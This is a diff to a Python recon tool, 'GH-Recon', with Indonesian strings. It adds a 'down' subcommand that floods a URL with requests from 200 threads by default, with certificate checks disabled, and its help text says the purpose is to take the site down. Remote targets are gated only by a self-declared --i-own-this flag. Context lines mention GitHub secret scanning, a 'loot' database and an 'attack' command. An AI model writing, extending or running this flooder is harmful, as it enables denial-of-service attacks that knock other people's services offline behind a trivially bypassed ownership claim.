@@ -1,8 +1,7 @@
 #!/usr/bin/env python3
 """
-GH-Recon v6 - Full GitHub Recon + Self Web Audit
-Support: localhost, private IP (192.168.x.x/10.x.x.x), domain sendiri (--i-own-this)
-Authorized security research only.
+GH-Recon v7 - Full GitHub Recon + Self Web Audit + Down (Stress Test)
+HANYA UNTUK LOCALHOST / DOMAIN MILIK SENDIRI.
 """
 
 import argparse
@@ -12,6 +11,8 @@ import re
 import socket
 import ssl
 import sys
+import threading
+import time
 from datetime import datetime
 from pathlib import Path
 from urllib.parse import urljoin, urlparse
@@ -102,15 +103,11 @@ def headers(token=None):
 def fetch(url, token=None):
     try:
         r = requests.get(url, headers=headers(token), timeout=20)
-        if r.status_code == 403:
-            console.print("[yellow]Rate limit. Pakai --token.[/yellow]")
-            return None
-        if r.status_code == 404:
+        if r.status_code in (403, 404):
             return None
         r.raise_for_status()
         return r.json()
-    except requests.RequestException as e:
-        console.print(f"[red]Error: {e}[/red]")
+    except requests.RequestException:
         return None
 
 
@@ -173,7 +170,7 @@ def scan_repo_for_secrets(owner, name, branch, token, max_files=100):
     return findings
 
 
-# ===================== WEB AUDIT (ATTACK) =====================
+# ===================== WEB GUARD =====================
 WEB_UA = "GHRecon-SelfAudit/1.0"
 
 
@@ -204,12 +201,13 @@ def web_guard(url, allow_remote=False):
     if not allow_remote:
         console.print(
             "[red]Target publik terdeteksi.\n"
-            "Kalau website/domain itu milikmu sendiri, jalankan dengan --i-own-this.[/red]"
+            "Kalau website/domain itu milikmu sendiri, tambahkan --i-own-this.[/red]"
         )
         sys.exit(1)
     console.print(f"[yellow]Remote target: {host} (konfirmasi pemilik sendiri)[/yellow]")
 
 
+# ===================== SELF WEB AUDIT =====================
 def web_check_headers(base):
     console.rule("[bold cyan]Security Headers[/bold cyan]")
     try:
@@ -346,6 +344,81 @@ def cmd_attack(args):
     console.print(Panel.fit(
         "Audit selesai. Hanya untuk website sendiri / lab.",
         title="Done",
+    ))
+
+
+# ===================== DOWN / STRESS TEST =====================
+def cmd_down(args):
+    url = args.url
+    web_guard(url, allow_remote=args.i_own_this)
+
+    threads = args.threads
+    duration = args.duration
+    method = args.method.upper()
+
+    console.rule(f"[bold red]STRESS TEST (DOWN): {url}[/bold red]")
+    console.print(
+        f"Threads: [bold]{threads}[/bold] | Duration: [bold]{duration}s[/bold] | "
+        f"Method: [bold]{method}[/bold]\n"
+        "[dim]Mulai dalam 3 detik... (Ctrl+C untuk stop)[/dim]"
+    )
+    time.sleep(3)
+
+    stop_event = threading.Event()
+    stats = {"ok": 0, "err": 0, "timeout": 0}
+    lock = threading.Lock()
+
+    def worker():
+        sess = requests.Session()
+        while not stop_event.is_set():
+            try:
+                if method == "GET":
+                    r = sess.get(url, timeout=5, verify=False)
+                elif method == "POST":
+                    r = sess.post(url, data={"x": "A" * 1024}, timeout=5, verify=False)
+                elif method == "HEAD":
+                    r = sess.head(url, timeout=5, verify=False)
+                else:
+                    r = sess.get(url, timeout=5, verify=False)
+                with lock:
+                    stats["ok"] += 1
+            except requests.Timeout:
+                with lock:
+                    stats["timeout"] += 1
+            except Exception:
+                with lock:
+                    stats["err"] += 1
+
+    threads_list = []
+    for _ in range(threads):
+        t = threading.Thread(target=worker, daemon=True)
+        t.start()
+        threads_list.append(t)
+
+    start = time.time()
+    try:
+        while time.time() - start < duration:
+            elapsed = int(time.time() - start)
+            with lock:
+                console.print(
+                    f"[dim][{elapsed}s] ok={stats['ok']} err={stats['err']} timeout={stats['timeout']}[/dim]",
+                    end="\r",
+                )
+            time.sleep(1)
+    except KeyboardInterrupt:
+        console.print("\n[yellow]Dihentikan manual.[/yellow]")
+
+    stop_event.set()
+    for t in threads_list:
+        t.join(timeout=2)
+
+    console.print("\n")
+    console.print(Panel.fit(
+        f"Request sukses: [green]{stats['ok']}[/green]\n"
+        f"Error: [red]{stats['err']}[/red]\n"
+        f"Timeout: [yellow]{stats['timeout']}[/yellow]\n"
+        f"Total: [bold]{stats['ok'] + stats['err'] + stats['timeout']}[/bold]",
+        title="Stress Test Result",
     ))
 
 
@@ -772,7 +845,7 @@ def cmd_loot(args):
 # ===================== MAIN =====================
 def main():
     p = argparse.ArgumentParser(
-        description="GH-Recon v6 - Full GitHub Recon + Self Web Audit",
+        description="GH-Recon v7 - Full GitHub Recon + Self Web Audit + Down",
     )
     p.add_argument("--token", help="GitHub token")
     p.add_argument("--db", help="Path loot.db (default: loot.db)")
@@ -821,11 +894,20 @@ def main():
     lt.add_argument("--output", help="Output file")
     lt.set_defaults(func=cmd_loot)
 
-    at = sub.add_parser("attack", help="Audit website sendiri (localhost/LAN/domain sendiri)")
+    at = sub.add_parser("attack", help="Audit website sendiri")
     at.add_argument("url", help="URL website sendiri")
     at.add_argument("--i-own-this", action="store_true",
                     help="Konfirmasi kamu pemilik domain/website remote")
     at.set_defaults(func=cmd_attack)
+
+    dn = sub.add_parser("down", help="Stress test website sendiri (bikin down)")
+    dn.add_argument("url", help="URL website sendiri, misal http://localhost:8000")
+    dn.add_argument("--threads", type=int, default=200, help="Jumlah thread")
+    dn.add_argument("--duration", type=int, default=30, help="Durasi (detik)")
+    dn.add_argument("--method", choices=["GET", "POST", "HEAD"], default="GET")
+    dn.add_argument("--i-own-this", action="store_true",
+                    help="Konfirmasi pemilik domain remote")
+    dn.set_defaults(func=cmd_down)
 
     args = p.parse_args()
     args.func(args)
